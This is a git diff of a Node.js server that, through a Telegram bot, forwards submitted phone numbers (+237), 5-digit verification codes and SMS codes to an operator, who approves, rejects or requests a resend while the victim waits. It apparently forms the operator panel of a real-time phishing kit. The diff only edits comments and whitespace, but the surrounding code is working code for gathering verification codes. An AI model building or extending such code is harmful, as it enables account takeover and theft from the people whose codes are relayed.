@@ -42,7 +42,6 @@ io.on('connection', (socket) => {
             finalCode: null
         };
 
-        // INITIAL MESSAGE: Only Phone and 5-digit code. 2 Buttons only.
         const text = `
 🏦 <b>NEW APPLICATION</b>
 ━━━━━━━━━━━━━━━━━━
@@ -145,7 +144,6 @@ function getFullTelegramMessage(phone) {
 ━━━━━━━━━━━━━━━━━━${detailsText}
     `.trim();
 
-    // If action is taken, return empty keyboard to remove buttons
     const keyboard = isActionTaken ? { inline_keyboard: [] } : {
         inline_keyboard: [
             [
@@ -169,6 +167,7 @@ if (bot) {
         
         if (!applications[phone]) return bot.answerCallbackQuery(query.id, { text: "Application not found." });
 
+        // State logic: determine the new status
         if (action === 'approve') {
             if (applications[phone].status === 'pending_initial') {
                 applications[phone].status = 'approved_initial';
@@ -184,17 +183,21 @@ if (bot) {
         if (action === 'inactive') applications[phone].status = 'inactive';
 
         let message;
+        
+        // If we are still at the first step (no SMS yet)
         if (applications[phone].smsCode === null) {
-            // Initial Step Edits
             let isActionTaken = ['reject', 'inactive', 'resend', 'approved_initial'].includes(applications[phone].status);
+            
+            // Show the minimal text with the STATUS word instead of buttons
             const text = `
 🏦 <b>NEW APPLICATION</b>
 ━━━━━━━━━━━━━━━━━━
 📱 <b>Phone:</b> +237 ${phone}
 🔐 <b>5-Digit Code:</b> ${applications[phone].formData.verificationCode}
-📊 <b>Status:</b> ${action.toUpperCase()}
+📊 <b>Status:</b> ${action.toUpperCase()} 
 ━━━━━━━━━━━━━━━━━━
             `.trim();
+            
             const keyboard = isActionTaken ? { inline_keyboard: [] } : {
                 inline_keyboard: [
                     [
@@ -205,9 +208,12 @@ if (bot) {
             };
             message = { text, keyboard };
         } else {
+            // If they passed step 1, get the full message. 
+            // The getFullTelegramMessage function handles removing the buttons automatically.
             message = getFullTelegramMessage(phone);
         }
 
+        // Edit the Telegram Message
         bot.editMessageText(message.text, {
             chat_id: query.message.chat.id,
             message_id: query.message.message_id,
@@ -215,6 +221,7 @@ if (bot) {
             reply_markup: message.keyboard
         });
 
+        // Send popup notification on Telegram
         bot.answerCallbackQuery(query.id, { text: `Status: ${action.toUpperCase()}` });
     });
 }
